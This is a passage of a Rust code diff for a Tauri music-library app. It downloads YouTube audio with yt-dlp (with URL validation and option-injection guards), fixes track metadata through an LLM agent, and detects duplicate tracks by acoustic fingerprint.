+            format!("{}/.cargo/bin/", home),
+            format!("{}/bin/", home),
+        ]
+    }
+}
+
+/// Candidate file names for a binary. Windows executables need `.exe`.
+pub fn command_filenames(windows: bool, name: &str) -> Vec<String> {
+    if windows {
+        vec![format!("{}.exe", name), name.to_string()]
+    } else {
+        vec![name.to_string()]
+    }
+}
+
+/// The PATH-lookup tool for the platform (`which` is Unix-only).
+pub fn path_finder(windows: bool) -> &'static str {
+    if windows {
+        "where"
+    } else {
+        "which"
+    }
+}
+
+/// Resolves `name` to an absolute path, checking well-known directories first
+/// (macOS GUI apps do not inherit a shell `$PATH`), then falling back to
+/// `which`/`where`.
+pub fn find_command(name: &str) -> Option<String> {
+    // Windows sets USERPROFILE, not HOME. The old fallback here was a hardcoded
+    // developer path, which is wrong on every machine but one.
+    let home = std::env::var("HOME")
+        .or_else(|_| std::env::var("USERPROFILE"))
+        .unwrap_or_default();
+    let local_appdata = std::env::var("LOCALAPPDATA").unwrap_or_default();
+    let program_files = std::env::var("ProgramFiles").unwrap_or_default();
+    let windows = cfg!(target_os = "windows");
+
+    for prefix in command_search_prefixes(windows, &home, &local_appdata, &program_files) {
+        for cand in command_filenames(windows, name) {
+            let full = format!("{}{}", prefix, cand);
+            if std::path::Path::new(&full).exists() {
+                return Some(full);
+            }
+        }
+    }
+
+    Command::new(path_finder(windows))
+        .arg(name)
+        .output()
+        .ok()
+        .filter(|o| o.status.success())
+        .and_then(|o| {
+            // `where` on Windows can print several matches; take the first line.
+            let s = String::from_utf8_lossy(&o.stdout);
+            let first = s.lines().next().unwrap_or("").trim().to_string();
+            if first.is_empty() {
+                None
+            } else {
+                Some(first)
+            }
+        })
+}
+
+#[tauri::command]
+#[allow(clippy::too_many_arguments)] // each parameter is a distinct IPC argument
+pub async fn download_youtube(
+    app: tauri::AppHandle,
+    state: tauri::State<'_, WatcherState>,
+    db_config: tauri::State<'_, crate::DbConfig>,
+    url: String,
+    agent_model: String,
+    api_key: String,
+    api_base_url: Option<String>,
+    is_playlist: bool,
+    playlist_limit: Option<u32>,
+    target_playlist: Option<String>,
+    // "bestaudio" (default), "192k" or "128k" — from the Settings screen.
+    audio_quality: Option<String>,
+    // Whether to run the iTunes/MusicBrainz/LLM metadata lookup tiers.
+    auto_fix_metadata: Option<bool>,
+) -> Result<String, String> {
+    // Reject anything that is not an http(s) URL on a supported host BEFORE it
+    // reaches yt-dlp — a leading '-' would otherwise be parsed as a CLI option.
+    let url = validate_media_url(&url)?;
+    let api_key = crate::secrets::resolve_api_key(&api_key);
+    let agent_model = crate::app_settings::resolve_model(&app, &agent_model);
+    let api_base_url = crate::app_settings::resolve_base_url_opt(&app, api_base_url);
+
+    let library_dir = {
+        let watched = state.watched_paths.lock().map_err(|e| e.to_string())?;
+        match watched.first() {
+            Some(path) => path.clone(),
+            None => return Err("Vui lòng chọn thư mục Library trước khi tải!".to_string()),
+        }
+    };
+
+    let raw_dir = library_dir.join(".raw");
+    std::fs::create_dir_all(&raw_dir).map_err(|e| e.to_string())?;
+
+    let ytdlp_bin = find_command("yt-dlp").ok_or_else(|| {
+        "yt-dlp không được cài đặt. Vui lòng chạy: uv tool install yt-dlp (hoặc pipx install yt-dlp)".to_string()
+    })?;
+
+    let db_path = db_config.db_path.clone();
+
+    // Create a unique task folder for this download session
+    let task_id = std::time::SystemTime::now()
+        .duration_since(std::time::UNIX_EPOCH)
+        .unwrap_or_default()
+        .as_nanos()
+        .to_string();
+    let task_dir = raw_dir.join(&task_id);
+    std::fs::create_dir_all(&task_dir).map_err(|e| e.to_string())?;
+
+    let (url, is_playlist) = (url, is_playlist);
+
+    // Map the UI's quality choice onto a yt-dlp `--audio-quality` value.
+    let ytdlp_quality = match audio_quality.as_deref().unwrap_or("bestaudio") {
+        "192k" | "192K" => "192K".to_string(),
+        "128k" | "128K" => "128K".to_string(),
+        _ => "0".to_string(),
+    };
+    let auto_fix = auto_fix_metadata.unwrap_or(true);
+
+    // We use std::thread::spawn so it doesn't block the Tauri async runtime
+    // for a long time, and we can just return a "Started" message to the UI.
+    std::thread::spawn(move || {
+        use std::io::{BufRead, BufReader};
+        use std::sync::mpsc;
+
+        emit_progress(&app, "downloading", 0.0, &url, "");
+
+        // Spawn yt-dlp with stdout piped so we can read progress lines.
+        // Resolve ffmpeg path for GUI apps that lack shell PATH.
+        let ffmpeg_dir = find_command("ffmpeg").map(|p| {
+            std::path::PathBuf::from(&p)
+                .parent()
+                .unwrap_or(std::path::Path::new("/usr/local/bin"))
+                .to_string_lossy()
+                .to_string()
+        });
+
+        let mut cmd = Command::new(&ytdlp_bin);
+        cmd.arg("-x")
+            .arg("--audio-format")
+            .arg("mp3")
+            // Honour the Settings > Download Quality choice. `0` is yt-dlp's
+            // "best VBR"; explicit bitrates are passed through as e.g. 192K.
+            .arg("--audio-quality")
+            .arg(&ytdlp_quality)
+            .arg("--write-info-json")
+            // Same weak-network settings as the streaming path: keep a flaky
+            // link limping to the end instead of failing the whole download.
+            .arg("--retries")
+            .arg("10")
+            .arg("--fragment-retries")
+            .arg("10")
+            .arg("--socket-timeout")
+            .arg("20")
+            .arg("--concurrent-fragments")
+            .arg("4")
+            .arg("--newline"); // force one-line-per-update progress
+
+        if !is_playlist {
+            cmd.arg("--no-playlist"); // Prevent downloading entire playlist if URL has &list=
+        } else if let Some(limit) = playlist_limit {
+            cmd.arg("--max-downloads").arg(limit.to_string());
+        }
+
+        cmd.arg("-P")
+            .arg(&task_dir)
+            .arg("-o")
+            .arg("%(id)s.%(ext)s")
+            .arg("--print")
+            .arg("after_move:FILE_READY:%(id)s");
+
+        if let Some(ref dir) = ffmpeg_dir {
+            cmd.arg("--ffmpeg-location").arg(dir);
+        }
+
+        let mut child = match cmd
+            // `--` marks the end of options so the URL can never be parsed as one.
+            .arg("--")
+            .arg(&url)
+            .stdout(std::process::Stdio::piped())
+            .stderr(std::process::Stdio::piped())
+            .spawn()
+        {
+            Ok(c) => c,
+            Err(e) => {
+                emit_progress(&app, "error", 0.0, &url, &format!("yt-dlp error: {}", e));
+                return;
+            }
+        };
+
+        let (tx, rx) = mpsc::channel::<String>();
+        let app_worker = app.clone();
+        let task_dir_worker = task_dir.clone();
+        let agent_model_worker = agent_model.clone();
+        let api_key_worker = api_key.clone();
+        let api_base_url_worker = api_base_url.clone();
+        let library_dir_worker = library_dir.clone();
+        let db_path_worker = db_path.clone();
+        let url_worker = url.clone();
+        let auto_fix_worker = auto_fix;
+
+        let worker_handle = std::thread::spawn(move || {
+            let mut success_count = 0;
+            let mut success_tracks: Vec<String> = Vec::new();
+            let mut errors = Vec::new();
+            let mut count = 0;
+            while let Ok(video_id) = rx.recv() {
+                count += 1;
+                let progress_msg = format!("Processing downloaded track #{}", count);
+                let res = process_single_video(
+                    &app_worker,
+                    &task_dir_worker,
+                    &video_id,
+                    &agent_model_worker,
+                    &api_key_worker,
+                    &api_base_url_worker,
+                    &library_dir_worker,
+                    &db_path_worker,
+                    &url_worker,
+                    &progress_msg,
+                    auto_fix_worker,
+                );
+                match res {
+                    Ok(track_name) => {
+                        success_count += 1;
+                        success_tracks.push(track_name);
+                    }
+                    Err(e) => errors.push(e),
+                }
+                // After processing one video, emit an event so the UI updates
+                crate::emit_all(&app_worker, "metadata_fixed", "single_track_processed");
+            }
+            (success_count, success_tracks, errors)
+        });
+
+        // Drain stderr on a dedicated thread. Reading it only *after* stdout
+        // hits EOF deadlocks as soon as yt-dlp fills the ~64 KB stderr pipe
+        // buffer (it blocks writing, we block reading stdout, nobody moves).
+        let stderr_handle = child.stderr.take().map(|stderr| {
+            std::thread::spawn(move || {
+                let reader = BufReader::new(stderr);
+                reader
+                    .lines()
+                    .map_while(Result::ok)
+                    .collect::<Vec<String>>()
+                    .join("\n")
+            })
+        });
+
+        // Read stdout line-by-line and parse progress.
+        if let Some(stdout) = child.stdout.take() {
+            let reader = BufReader::new(stdout);
+            for line in reader.lines().map_while(Result::ok) {
+                // yt-dlp progress lines look like:
+                //   [download]  45.2% of   5.23MiB at  1.20MiB/s ETA 00:02
+                if line.contains("[download]") && line.contains('%') {
+                    if let Some(pct_str) = line.split('%').next() {
+                        let pct_str =
+                            pct_str.trim_start_matches(|c: char| !c.is_ascii_digit() && c != '.');
+                        if let Ok(pct) = pct_str.trim().parse::<f64>() {
+                            emit_progress(&app, "downloading", pct.min(100.0), &url, "");
+                        }
+                    }
+                }
+                // Detect conversion phase
+                if line.contains("[ExtractAudio]") || line.contains("[ffmpeg]") {
+                    emit_progress(&app, "converting", 95.0, &url, "");
+                }
+                // Detect completion of a file via --exec
+                if line.starts_with("FILE_READY:") {
+                    let video_id = line.trim_start_matches("FILE_READY:").trim().to_string();
+                    if !video_id.is_empty() {
+                        let _ = tx.send(video_id);
+                    }
+                }
+            }
+        }
+
+        // Collect the stderr text produced by the drain thread above.
+        let stderr_output = stderr_handle
+            .and_then(|h| h.join().ok())
+            .unwrap_or_default();
+
+        let status = child.wait();
+        // Close the channel so the worker thread can finish
+        drop(tx);
+        // Wait for the worker thread to finish processing all files
+        let worker_res = worker_handle.join().unwrap_or((0, Vec::new(), Vec::new()));
+        let mut success_count = worker_res.0;
+        let mut success_tracks = worker_res.1;
+        let mut errors = worker_res.2;
+
+        match status {
+            Ok(s) if s.success() || s.code() == Some(101) => {
+                // Code 101 means --max-downloads limit reached, which is expected success.
+                // Any lingering files in task_dir that somehow missed FILE_READY event?
+                // For safety, let's process anything remaining.
+                if let Ok(entries) = std::fs::read_dir(&task_dir) {
+                    for entry in entries.flatten() {
+                        let path = entry.path();
+                        if path.extension().and_then(|e| e.to_str()) == Some("json") {
+                            if let Some(stem) = path.file_stem().and_then(|s| s.to_str()) {
+                                let video_id =
+                                    stem.strip_suffix(".info").unwrap_or(stem).to_string();
+                                let res = process_single_video(
+                                    &app,
+                                    &task_dir,
+                                    &video_id,
+                                    &agent_model,
+                                    &api_key,
+                                    &api_base_url,
+                                    &library_dir,
+                                    &db_path,
+                                    &url,
+                                    "Processing remaining tracks...",
+                                    auto_fix,
+                                );
+                                match res {
+                                    Ok(track_name) => {
+                                        success_count += 1;
+                                        success_tracks.push(track_name);
+                                    }
+                                    Err(e) => errors.push(e),
+                                }
+                            }
+                        }
+                    }
+                }
+
+                // Cleanup task directory
+                let _ = std::fs::remove_dir_all(&task_dir);
+
+                emit_progress(&app, "done", 100.0, &url, "");
+                crate::emit_all(&app, "metadata_fixed", "download_youtube_finished");
+                crate::emit_all(
+                    &app,
+                    "agent-download-finished",
+                    serde_json::json!({
+                        "url": url,
+                        "successCount": success_count,
+                        "successTracks": success_tracks,
+                        "errors": errors,
+                        "targetPlaylist": target_playlist,
+                    }),
+                );
+            }
+            Ok(o) => {
+                let code = o.code().unwrap_or(-1);
+                // Extract the most useful error line from stderr
+                let detail = stderr_output
+                    .lines()
+                    .rfind(|l| l.contains("ERROR") || l.contains("error") || l.contains("Sign in"))
+                    .unwrap_or("Không rõ lỗi")
+                    .to_string();
+                let msg = format!("yt-dlp lỗi (code {}): {}", code, detail);
+                eprintln!("yt-dlp stderr:\n{}", stderr_output);
+                errors.push(msg.clone());
+                emit_progress(&app, "error", 0.0, &url, &msg);
+                let _ = std::fs::remove_dir_all(&task_dir);
+                crate::emit_all(
+                    &app,
+                    "agent-download-finished",
+                    serde_json::json!({
+                        "url": url,
+                        "successCount": success_count,
+                        "successTracks": success_tracks,
+                        "errors": errors,
+                        "targetPlaylist": target_playlist,
+                    }),
+                );
+            }
+            Err(e) => {
+                let msg = format!("Failed to wait on yt-dlp: {}", e);
+                eprintln!("{}", msg);
+                errors.push(msg.clone());
+                emit_progress(&app, "error", 0.0, &url, &msg);
+                let _ = std::fs::remove_dir_all(&task_dir);
+                crate::emit_all(
+                    &app,
+                    "agent-download-finished",
+                    serde_json::json!({
+                        "url": url,
+                        "successCount": success_count,
+                        "successTracks": success_tracks,
+                        "errors": errors,
+                        "targetPlaylist": target_playlist,
+                    }),
+                );
+            }
+        }
+    });
+
+    Ok("Đã bắt đầu tải xuống trong background. Vui lòng chờ...".to_string())
+}
+
+#[tauri::command]
+#[allow(clippy::too_many_arguments)] // each parameter is a distinct IPC argument
+pub fn fix_metadata(
+    app: tauri::AppHandle,
+    track_id: String,
+    file_path: String,
+    title: String,
+    artist: String,
+    agent_model: String,
+    api_key: String,
+    api_base_url: Option<String>,
+    state: tauri::State<'_, WatcherState>,
+    db_config: tauri::State<'_, crate::DbConfig>,
+) -> Result<String, String> {
+    let api_key = crate::secrets::resolve_api_key(&api_key);
+    let agent_model = crate::app_settings::resolve_model(&app, &agent_model);
+    let api_base_url = crate::app_settings::resolve_base_url_opt(&app, api_base_url);
+    let path = std::path::Path::new(&file_path);
+    if !path.exists() {
+        return Err("File not found".into());
+    }
+
+    // `fix_metadata` rewrites tags, moves the file and then DELETES the original.
+    // Without this check any caller could hand it an arbitrary path (e.g.
+    // "~/Documents/taxes.pdf") and have it destroyed. Only paths this app
+    // actually tracks in its library are eligible.
+    {
+        use tauri::Manager;
+        let db_state = app
+            .try_state::<crate::db::DbState>()
+            .ok_or_else(|| "Database not ready".to_string())?;
+        let conn = db_state.conn.lock().map_err(|e| e.to_string())?;
+        let tracked: i64 = conn
+            .query_row(
+                "SELECT (SELECT COUNT(*) FROM tracks WHERE file_path = ?1)
+                      + (SELECT COUNT(*) FROM track_sources WHERE file_path = ?1)",
+                rusqlite::params![&file_path],
+                |row| row.get(0),
+            )
+            .unwrap_or(0);
+        if tracked == 0 {
+            return Err(format!(
+                "Cannot fix metadata: '{}' is not a tracked library file",
+                file_path
+            ));
+        }
+    }
+
+    // BUG-13: use map_err instead of unwrap to avoid panic on poisoned mutex.
+    let library_path = {
+        let p = state.watched_paths.lock().map_err(|e| e.to_string())?;
+        p.first()
+            .cloned()
+            .unwrap_or_else(|| std::path::PathBuf::from("Library"))
+    };
+    let raw_dir = library_path.join(".raw");
+    std::fs::create_dir_all(&raw_dir).map_err(|e| e.to_string())?;
+
+    // ISSUE-23: Use millis for a unique ID to avoid collisions if called
+    // twice within the same second.
+    let timestamp = std::time::SystemTime::now()
+        .duration_since(std::time::UNIX_EPOCH)
+        .unwrap_or_default()
+        .as_millis();
+    let id = format!("fix_{}", timestamp);
+
+    let target_mp3 = raw_dir.join(format!("{}.mp3", id));
+    std::fs::copy(path, &target_mp3).map_err(|e| e.to_string())?;
+
+    // Capture the original path before moving it into the thread.
+    let original_path = path.to_path_buf();
+    let db_path = db_config.db_path.clone();
+    let api_base = api_base_url;
+
+    // Helper to emit progress
+    let emit_fix_progress = |app: &tauri::AppHandle,
+                             track_id: &str,
+                             step: &str,
+                             message: &str,
+                             metadata: Option<&serde_json::Value>| {
+        let mut payload = serde_json::json!({
+            "trackId": track_id,
+            "step": step,
+            "message": message
+        });
+        if let Some(m) = metadata {
+            payload["metadata"] = m.clone();
+        }
+        crate::emit_all(app, "fix-metadata-progress", payload);
+    };
+
+    let track_id_clone = track_id.clone();
+
+    std::thread::spawn(move || {
+        // Step 1: Searching
+        emit_fix_progress(
+            &app,
+            &track_id_clone,
+            "searching",
+            "Đang tìm kiếm thông tin qua AI...",
+            None,
+        );
+
+        let prompt = format!(
+            "You are a music metadata expert. Find the accurate metadata for the track '{}' by '{}'. Use the web_search tool to find the exact album, release year, and genre. Once found, output ONLY a JSON object with keys: title, artist, album, genre, year, cover_url. Do not output any markdown formatting or other text.",
+            title, artist
+        );
+        let system_context =
+            "You are Omni Music's smart agent. You have access to DuckDuckGo via web_search.";
+
+        let meta = match crate::agent::run_agent_loop(
+            vec![
+                crate::agent::ChatMessage {
+                    role: "system".to_string(),
+                    content: system_context.to_string(),
+                    tool_calls: None,
+                    tool_call_id: None,
+                },
+                crate::agent::ChatMessage {
+                    role: "user".to_string(),
+                    content: prompt,
+                    tool_calls: None,
+                    tool_call_id: None,
+                },
+            ],
+            &agent_model,
+            &api_base,
+            &api_key,
+            &app,
+            // Metadata lookup runs on no one's behalf: it never emits a
+            // playback action, so there is no device to address.
+            "",
+        ) {
+            Ok(json_str) => {
+                let cleaned = json_str
+                    .trim()
+                    .trim_start_matches("```json")
+                    .trim_start_matches("```")
+                    .trim_end_matches("```")
+                    .trim();
+                match serde_json::from_str::<serde_json::Value>(cleaned) {
+                    Ok(parsed) => {
+                        // Step 2: Found metadata
+                        emit_fix_progress(
+                            &app,
+                            &track_id_clone,
+                            "found",
+                            &format!(
+                                "Đã tìm thấy: {} — {}",
+                                parsed
+                                    .get("title")
+                                    .and_then(|v| v.as_str())
+                                    .unwrap_or(&title),
+                                parsed
+                                    .get("artist")
+                                    .and_then(|v| v.as_str())
+                                    .unwrap_or(&artist)
+                            ),
+                            Some(&parsed),
+                        );
+                        parsed
+                    }
+                    Err(_) => {
+                        let fallback = crate::downloader::categorize_track(
+                            &title,
+                            &artist,
+                            "",
+                            "",
+                            &agent_model,
+                            &api_key,
+                            &api_base,
+                        );
+                        emit_fix_progress(
+                            &app,
+                            &track_id_clone,
+                            "found",
+                            "Sử dụng metadata phân tích từ tên file",
+                            Some(&fallback),
+                        );
+                        fallback
+                    }
+                }
+            }
+            Err(e) => {
+                emit_fix_progress(
+                    &app,
+                    &track_id_clone,
+                    "error",
+                    &format!("Lỗi tìm kiếm AI: {}", e),
+                    None,
+                );
+                crate::emit_all(&app, "metadata_fixed", "fix_metadata_finished");
+                return;
+            }
+        };
+
+        // Step 3: Applying tags
+        emit_fix_progress(
+            &app,
+            &track_id_clone,
+            "applying",
+            "Đang ghi thẻ ID3 và ảnh bìa...",
+            None,
+        );
+
+        // Direct pipeline: apply tags → move → insert DB
+        let final_path = apply_tags_and_move(&target_mp3, &meta, &library_path);
+
+        if let Some(ref target) = final_path {
+            // Delete the original (untagged) file
+            let _ = std::fs::remove_file(&original_path);
+
+            // Step 4: Updating database
+            emit_fix_progress(
+                &app,
+                &track_id_clone,
+                "database",
+                "Đang cập nhật database...",
+                None,
+            );
+
+            // Insert into database immediately
+            match crate::db::open_db(&db_path) {
+                Ok(conn) => {
+                    let old_path = original_path.to_string_lossy().to_string();
+                    let old_id_opt =
+                        crate::db::get_track_id_by_path(&conn, &old_path).unwrap_or(None);
+
+                    match crate::scanner::parse_track(target) {
+                        Ok(track) => {
+                            let new_id = track.id.clone();
+                            let _ = crate::db::insert_track(&conn, &track);
+
+                            if let Some(old_id) = old_id_opt {
+                                if old_id != new_id {
+                                    // Migrate foreign keys to preserve user data
+                                    let _ = conn.execute(
+                                        "UPDATE OR IGNORE playlist_tracks SET track_id = ?1 WHERE track_id = ?2",
+                                        rusqlite::params![new_id, old_id],
+                                    );
+                                    let _ = conn.execute(
+                                        "UPDATE OR IGNORE playback_history SET track_id = ?1 WHERE track_id = ?2",
+                                        rusqlite::params![new_id, old_id],
+                                    );
+                                }
+                            }
+
+                            // Remove old DB entry for the original path safely
+                            if old_path != target.to_string_lossy() {
+                                let _ = crate::db::delete_track_by_path(&conn, &old_path);
+                            }
+
+                            // Step 5: Done
+                            emit_fix_progress(
+                                &app,
+                                &track_id_clone,
+                                "done",
+                                &format!(
+                                    "Hoàn tất! {} — {}",
+                                    meta.get("title").and_then(|v| v.as_str()).unwrap_or("?"),
+                                    meta.get("artist").and_then(|v| v.as_str()).unwrap_or("?")
+                                ),
+                                Some(&meta),
+                            );
+                        }
+                        Err(e) => {
+                            emit_fix_progress(
+                                &app,
+                                &track_id_clone,
+                                "error",
+                                &format!("Lỗi parse track: {}", e),
+                                None,
+                            );
+                        }
+                    }
+                }
+                Err(e) => {
+                    emit_fix_progress(
+                        &app,
+                        &track_id_clone,
+                        "error",
+                        &format!("Lỗi mở database: {}", e),
+                        None,
+                    );
+                }
+            }
+        } else {
+            emit_fix_progress(
+                &app,
+                &track_id_clone,
+                "error",
+                "Lỗi ghi thẻ ID3 hoặc di chuyển file",
+                None,
+            );
+        }
+
+        crate::emit_all(&app, "metadata_fixed", "fix_metadata_finished");
+    });
+
+    Ok(track_id)
+}
+
+fn emit_progress(app: &tauri::AppHandle, phase: &str, pct: f64, title: &str, error: &str) {
+    crate::emit_all(
+        app,
+        "download_progress",
+        serde_json::json!({
+            "phase": phase,
+            "percent": pct,
+            "title": title,
+            "error": error,
+        }),
+    );
+}
+
+#[allow(clippy::too_many_arguments)] // each parameter is a distinct IPC argument
+/// Strip everything that varies between copies of the same song.
+///
+/// "Ava Max - Kings & Queens [Official Music Video]" and "Kings & Queens
+/// (feat. Nobody)" have to land on the same key, because this only narrows the
+/// candidate set — the fingerprint below is what actually decides.
+fn normalised_key(text: &str) -> String {
+    let lower = text.to_lowercase();
+    let mut out = String::with_capacity(lower.len());
+    let mut depth = 0i32;
+    for ch in lower.chars() {
+        match ch {
+            '(' | '[' => depth += 1,
+            ')' | ']' => depth = (depth - 1).max(0),
+            _ if depth > 0 => {}
+            c if c.is_alphanumeric() => out.push(c),
+            _ => {}
+        }
+    }
+    for noise in [
+        "officialmusicvideo",
+        "officialvideo",
+        "officialaudio",
+        "lyricvideo",
+        "audio",
+        "hd",
+        "4k",
+        "remaster",
+    ] {
+        out = out.replace(noise, "");
+    }
+    out
+}
+
+/// What to do with a file that just finished downloading.
+pub(crate) enum DupVerdict {
+    /// Nothing like it in the library.
+    Fresh,
+    /// The library copy is at least as good; drop the new file.
+    KeepExisting { title: String },
+    /// The new file is better; the old row and file should go.
+    ReplaceExisting {
+        id: String,
+        path: String,
+        title: String,
+    },
+}
+
+/// Bitrate proxy: bytes per second of audio. Good enough to rank two copies
+/// of the same recording without decoding either of them.
+fn quality_score(path: &std::path::Path, duration_secs: u32) -> f64 {
+    let bytes = std::fs::metadata(path)
+        .map(|m| m.len() as f64)
+        .unwrap_or(0.0);
+    if duration_secs == 0 {
+        return bytes;
+    }
+    bytes / duration_secs as f64
+}
+
+/// Decide whether `new_path` duplicates something already in the library.
+///
+/// Three layers, cheap first: provenance (same YouTube id), then a normalised
+/// title/artist + duration filter to pick candidates, then the acoustic
+/// fingerprint to actually decide. Renaming to "Title (1).mp3" — the old
+/// behaviour — meant every re-download silently doubled the library.
+pub(crate) fn classify_download(
+    conn: &rusqlite::Connection,
+    new_path: &std::path::Path,
+    video_id: &str,
+    title: &str,
+    artist: &str,
+) -> DupVerdict {
+    // Layer 0: have we downloaded this exact video before?
+    if let Ok(mut stmt) =
+        conn.prepare("SELECT id, title, file_path, duration FROM tracks WHERE video_id = ?1 AND source_type != 'stream'")
+    {
+        let hit = stmt
+            .query_row(rusqlite::params![video_id], |r| {
+                Ok((
+                    r.get::<_, String>(0)?,
+                    r.get::<_, String>(1)?,
+                    r.get::<_, String>(2)?,
+                    r.get::<_, u32>(3)?,
+                ))
+            })
+            .ok();
+        if let Some((id, existing_title, path, duration)) = hit {
+            if std::path::Path::new(&path).exists() {
+                return rank(new_path, &id, &path, &existing_title, duration);
+            }
+        }
+    }
+
+    // Layer 1: narrow by name and length, so the expensive step runs on a
+    // handful of rows instead of the whole library.
+    let want = normalised_key(&format!("{}{}", artist, title));
+    let new_duration = crate::scanner::parse_track(new_path)
+        .map(|t| t.duration)
+        .unwrap_or(0);
+    let mut candidates: Vec<(String, String, String, u32, String)> = Vec::new();
+    if let Ok(mut stmt) = conn.prepare(
+        "SELECT t.id, t.title, t.file_path, t.duration, COALESCE(t.fingerprint, '')
+           FROM tracks t
+           JOIN albums al ON al.id = t.album_id
+           JOIN artists a ON a.id = al.artist_id
+          WHERE t.source_type != 'stream' AND t.fingerprint_status = 'done'",
+    ) {
+        if let Ok(rows) = stmt.query_map([], |r| {
+            Ok((
+                r.get::<_, String>(0)?,
+                r.get::<_, String>(1)?,
+                r.get::<_, String>(2)?,
+                r.get::<_, u32>(3)?,
+                r.get::<_, String>(4)?,
+            ))
+        }) {
+            for row in rows.flatten() {
+                let close_enough = new_duration == 0
+                    || row.3 == 0
+                    || (row.3 as i64 - new_duration as i64).abs() <= 3;
+                if !close_enough || row.4.is_empty() {
+                    continue;
+                }
+                let key = normalised_key(&row.1);
+                // Either the titles agree, or the downloaded name contains the
+                // library one — YouTube titles carry the artist and a lot of
+                // decoration the library copy does not.
+                if key == normalised_key(title) || (!key.is_empty() && want.contains(&key)) {
+                    candidates.push(row);
+                }
+            }
+        }
+    }
+    candidates.dedup_by(|a, b| a.0 == b.0);
+    if candidates.is_empty() {
+        return DupVerdict::Fresh;
+    }
+
+    // Layer 2: the acoustic fingerprint decides.
+    let Ok(fp_json) = crate::worker::generate_fingerprint(&new_path.to_string_lossy()) else {
+        return DupVerdict::Fresh;
+    };
+    let new_fp: Vec<u32> = serde_json::from_str(&fp_json).unwrap_or_default();
+    if new_fp.is_empty() {
+        return DupVerdict::Fresh;
+    }
+    let config = rusty_chromaprint::Configuration::preset_test2();
+    for (id, existing_title, path, duration, fp) in candidates {
+        let Ok(other) = serde_json::from_str::<Vec<u32>>(&fp) else {
+            continue;
+        };
+        let Ok(segments) = rusty_chromaprint::match_fingerprints(&new_fp, &other, &config) else {
+            continue;
+        };
+        let matched: f32 = segments.iter().map(|s| s.duration(&config)).sum();
+        if matched >= crate::worker::FINGERPRINT_MATCH_SECONDS
+            && std::path::Path::new(&path).exists()
+        {
+            return rank(new_path, &id, &path, &existing_title, duration);
+        }
+    }
+    DupVerdict::Fresh
+}
+
+/// Keep whichever copy is better: longer first (a truncated download is the
+/// worst outcome), then higher bitrate.
+fn rank(
+    new_path: &std::path::Path,
+    existing_id: &str,
+    existing_path: &str,
+    existing_title: &str,
+    existing_duration: u32,
+) -> DupVerdict {
+    let new_duration = crate::scanner::parse_track(new_path)
+        .map(|t| t.duration)
+        .unwrap_or(0);
+    // The library copy wins unless it is demonstrably broken. A download is
+    // "better" only when it is materially longer — the case that matters is a
+    // truncated file. Swapping a file the user already owns for a YouTube rip
+    // because it happens to carry a few more kbps is not an improvement they
+    // asked for, and it is not reversible.
+    let new_better = new_duration > existing_duration + 5 && existing_duration > 0;
+    let _ = (existing_path, quality_score(new_path, new_duration));
+    if new_better {
+        DupVerdict::ReplaceExisting {
+            id: existing_id.to_string(),
+            path: existing_path.to_string(),
+            title: existing_title.to_string(),
+        }
+    } else {
+        DupVerdict::KeepExisting {
+            title: existing_title.to_string(),
+        }
+    }
+}
+
+fn process_single_video(
+    app: &tauri::AppHandle,
+    task_dir: &std::path::Path,
+    video_id: &str,
+    agent_model: &str,
+    api_key: &str,
+    api_base_url: &str,
+    library_dir: &std::path::Path,
+    db_path: &std::path::Path,
+    url: &str,
+    progress_msg: &str,
+    auto_fix_metadata: bool,
+) -> Result<String, String> {
+    let info_json = task_dir.join(format!("{}.info.json", video_id));
+    if !info_json.exists() {
+        return Err(format!("Could not find info_json for video {}", video_id));
+    }
+
+    emit_progress(app, "processing", 100.0, url, progress_msg);
+
+    let raw_json = info_json.with_extension("").with_extension("raw.json");
+    let _ = std::fs::rename(&info_json, &raw_json);
+
+    let yt_meta = std::fs::read_to_string(&raw_json)
+        .ok()
+        .and_then(|s| serde_json::from_str::<serde_json::Value>(&s).ok());
+
+    let yt_title = yt_meta
+        .as_ref()
+        .and_then(|v| v.get("title").and_then(|t| t.as_str()))
+        .unwrap_or("")
+        .to_string();
+    let yt_uploader = yt_meta
+        .as_ref()
+        .and_then(|v| v.get("uploader").and_then(|t| t.as_str()))
+        .unwrap_or("")
+        .to_string();
+    let yt_album = yt_meta
+        .as_ref()
+        .and_then(|v| v.get("album").and_then(|t| t.as_str()))
+        .unwrap_or("")
+        .to_string();
+    let yt_thumbnail = yt_meta
+        .as_ref()
+        .and_then(|v| v.get("thumbnail").and_then(|t| t.as_str()))
+        .unwrap_or("")
+        .to_string();
+
+    let meta = categorize_track_with_lookup(
+        &yt_title,
+        &yt_uploader,
+        &yt_album,
+        &yt_thumbnail,
+        agent_model,
+        api_key,
+        api_base_url,
+        auto_fix_metadata,
+    );
+    let artist = meta
+        .get("artist")
+        .and_then(|a| a.as_str())
+        .unwrap_or("Unknown");
+    let title = meta
+        .get("title")
+        .and_then(|a| a.as_str())
+        .unwrap_or("Unknown");
+    let track_name = format!("{} - {}", artist, title);
+
+    let mp3_path = task_dir.join(format!("{}.mp3", video_id));
+    if mp3_path.exists() {
+        // Decide while the file is still in the staging directory and can
+        // simply be dropped. The old behaviour — renaming to "Title (1).mp3"
+        // — meant every re-download silently doubled the library.
+        if let Ok(conn) = crate::db::open_db(db_path) {
+            match classify_download(&conn, &mp3_path, video_id, title, artist) {
+                DupVerdict::KeepExisting { title: existing } => {
+                    let _ = std::fs::remove_file(&mp3_path);
+                    let _ = std::fs::remove_file(&raw_json);
+                    // Record the provenance anyway, so the next attempt at this
+                    // same video is answered without spending any bandwidth.
+                    let _ = conn.execute(
+                        "UPDATE tracks SET video_id = ?1 WHERE title = ?2 AND video_id IS NULL",
+                        rusqlite::params![video_id, existing],
+                    );
+                    crate::emit_all(
+                        app,
+                        "download-duplicate",
+                        serde_json::json!({ "title": existing, "kept": "existing" }),
+                    );
+                    return Ok(format!("{} (da co san trong thu vien)", existing));
+                }
+                DupVerdict::ReplaceExisting {
+                    id,
+                    path,
+                    title: existing,
+                } => {
+                    // The new copy is longer or higher bitrate, so retire the
+                    // old one instead of leaving two rows that look identical.
+                    let _ = std::fs::remove_file(&path);
+                    let _ = conn.execute("DELETE FROM tracks WHERE id = ?1", rusqlite::params![id]);
+                    crate::emit_all(
+                        app,
+                        "download-duplicate",
+                        serde_json::json!({ "title": existing, "kept": "new" }),
+                    );
+                }
+                DupVerdict::Fresh => {}
+            }
+        }
+        let final_path = apply_tags_and_move(&mp3_path, &meta, library_dir);
+        if let Some(ref target) = final_path {
+            if let Ok(conn) = crate::db::open_db(db_path) {
+                if let Ok(mut track) = crate::scanner::parse_track(target) {
+                    // Provenance for layer 0 of the duplicate check.
+                    track.video_id = Some(video_id.to_string());
